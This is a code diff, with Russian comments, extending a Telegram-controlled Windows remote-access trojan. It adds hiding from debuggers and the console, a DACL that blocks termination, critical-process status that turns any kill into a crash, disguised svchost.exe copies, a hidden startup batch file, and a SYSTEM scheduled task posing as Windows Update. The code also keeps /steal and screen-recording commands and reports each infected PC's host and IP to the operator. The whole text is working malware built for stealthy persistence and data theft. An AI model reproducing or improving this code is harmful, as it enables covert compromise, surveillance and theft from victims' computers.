@@ -37,57 +37,56 @@ ALLOWED_USER = None
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 
-# ================= КРИТИЧНОСТЬ =================
+# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
 
-def hide_from_task_manager():
-    """Скрываем процесс из вкладки 'Приложения' и маскируем под системный"""
+def hide_and_protect():
+    """Скрыть окно, защитить процесс от завершения, сделать критичным"""
     try:
         kernel32 = ctypes.windll.kernel32
         ntdll = ctypes.windll.ntdll
 
-        # 1) Скрыть окно консоли
+        # 1) скрыть консоль
         hwnd = kernel32.GetConsoleWindow()
         if hwnd:
             ctypes.windll.user32.ShowWindow(hwnd, 0)
 
-        # 2) NtSetInformationThread — ThreadHideFromDebugger (0x11)
-        #    Скрывает поток от отладчиков и частично от мониторов
+        # 2) скрыть поток от отладчиков
         h_thread = kernel32.GetCurrentThread()
-        THREAD_HIDE_FROM_DEBUGGER = 0x11
-        ntdll.NtSetInformationThread(h_thread, THREAD_HIDE_FROM_DEBUGGER, None, 0)
+        try:
+            ntdll.NtSetInformationThread(h_thread, 0x11, None, 0)
+        except Exception:
+            pass
 
-        # 3) Запретить завершение процесса (PROCESS_TERMINATE) для всех
+        # 3) DACL: запретить PROCESS_TERMINATE
         pid = os.getpid()
-        h_proc = win32api.OpenProcess(
-            win32con.PROCESS_SET_INFORMATION, False, pid
-        )
-        dacl = win32security.ACL()
-        everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-        dacl.AddAccessDeniedAce(
-            win32security.ACL_REVISION,
-            win32con.PROCESS_TERMINATE,
-            everyone
-        )
-        sd = win32security.SECURITY_DESCRIPTOR()
-        sd.SetSecurityDescriptorDacl(1, dacl, 0)
-        win32security.SetSecurityInfo(
-            h_proc,
-            win32security.SE_KERNEL_OBJECT,
-            win32security.DACL_SECURITY_INFORMATION,
-            None, None, dacl, None
-        )
-        win32api.CloseHandle(h_proc)
+        try:
+            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
+            dacl = win32security.ACL()
+            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            sd = win32security.SECURITY_DESCRIPTOR()
+            sd.SetSecurityDescriptorDacl(1, dacl, 0)
+            win32security.SetSecurityInfo(
+                h_proc, win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+            )
+            win32api.CloseHandle(h_proc)
+        except Exception:
+            pass
 
-        # 4) Realtime-приоритет
+        # 4) приоритет Realtime
         try:
             psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
         except Exception:
             pass
 
-        # 5) Не выгружать при логоффе/завершении сеанса
-        kernel32.SetProcessShutdownParameters(0x4FF, 0)
+        # 5) не выгружать при логоффе
+        try:
+            kernel32.SetProcessShutdownParameters(0x4FF, 0)
+        except Exception:
+            pass
 
-        # 6) Сделать процесс системно-критичным (нельзя завершить без BSOD)
+        # 6) критичный процесс: попытка завершения = BSOD
         try:
             ntdll.RtlSetProcessIsCritical(1, 0, 0)
         except Exception:
@@ -95,8 +94,70 @@ def hide_from_task_manager():
     except Exception:
         pass
 
+def unset_critical_and_cleanup():
+    """Снимает критичность, чистит копии/автозагрузку/задачу и завершает процесс"""
+    try:
+        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
+    except Exception:
+        pass
+
+    appdata = os.environ.get("APPDATA", "")
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    copies = [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
+        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
+    ]
+    for p in copies:
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    startup = os.path.join(
+        appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
+    )
+    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
+        p = os.path.join(startup, old)
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    try:
+        subprocess.run(
+            ["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+        )
+    except Exception:
+        pass
+
+    try:
+        subprocess.run(
+            ["sc", "delete", "WinUpdateSvc"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+        )
+    except Exception:
+        pass
+
+    try:
+        cfg_file = os.path.join(appdata, "Microsoft", "Windows", "Caches", "win_id.dat")
+        if os.path.exists(cfg_file):
+            os.remove(cfg_file)
+    except Exception:
+        pass
+
+    try:
+        send_message("🧹 /close: копии, автозагрузка и задача удалены. Процесс завершён.")
+    except Exception:
+        pass
+    time.sleep(1)
+    os._exit(0)
+
 def block_terminate_self():
-    """Дополнительно: поток, который перепроверяет DACL и возвращает запрет"""
+    """Перепроверяет DACL каждые 30 секунд"""
     while True:
         try:
             pid = os.getpid()
@@ -551,6 +612,8 @@ def handle_command(text):
         threading.Thread(target=record_screen, args=(30, 10), daemon=True).start()
     elif t.startswith("/steal"):
         threading.Thread(target=do_steal, daemon=True).start()
+    elif t.startswith("/close"):
+        threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
 
 # ================= POLLING =================
 
@@ -581,7 +644,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК + ВОССТАНОВЛЕНИЕ =================
+# ================= АВТОЗАПУСК / SYSTEM / НОМЕР ПК =================
 
 def get_computer_number():
     try:
@@ -626,6 +689,25 @@ def ensure_copies():
             pass
     return created
 
+def install_as_scheduled_task():
+    if not ctypes.windll.shell32.IsUserAnAdmin():
+        return False
+    exe = sys.executable
+    try:
+        subprocess.run(
+            ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
+             "/TR", f'"{exe}"', "/SC", "ONLOGON", "/RU", "SYSTEM",
+             "/RL", "HIGHEST", "/F"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, check=True
+        )
+        subprocess.run(
+            ["schtasks", "/Run", "/TN", "WindowsUpdateTask"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+        )
+        return True
+    except Exception:
+        return False
+
 def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
@@ -635,7 +717,6 @@ def add_to_startup():
     )
     os.makedirs(startup, exist_ok=True)
 
-    # удаляем старые битые записи
     for old in ("svchost.exe", "svchost.lnk", "svchost.bat", "OneDriveSync.bat"):
         p = os.path.join(startup, old)
         try:
@@ -647,17 +728,12 @@ def add_to_startup():
     copies = ensure_copies()
     if not copies:
         return
-    target = copies[0]  # основная копия в WindowsUpdate
+    target = copies[0]
 
     bat = os.path.join(startup, "OneDriveSync.bat")
     try:
         with open(bat, "w") as f:
             f.write(f'@echo off\nstart "" "{target}"\n')
-    except Exception:
-        pass
-
-    # скрыть батник в автозагрузке (атрибут hidden)
-    try:
         subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
     except Exception:
         pass
@@ -677,16 +753,18 @@ def notify_startup():
         os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
         os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
     ]
-    copies_txt = "\n".join(copies)
     send_message(
         f"✅ ПК #{num} запустился\n"
         f"🖥 {host}\n"
         f"🌐 {ip}\n"
-        f"📁 Копии для восстановления:\n{copies_txt}"
+        f"📁 Копии для восстановления:\n" + "\n".join(copies)
     )
 
 def main():
-    hide_from_task_manager()
+    if getattr(sys, "frozen", False) and ctypes.windll.shell32.IsUserAnAdmin():
+        install_as_scheduled_task()
+
+    hide_and_protect()
     threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
     notify_startup()
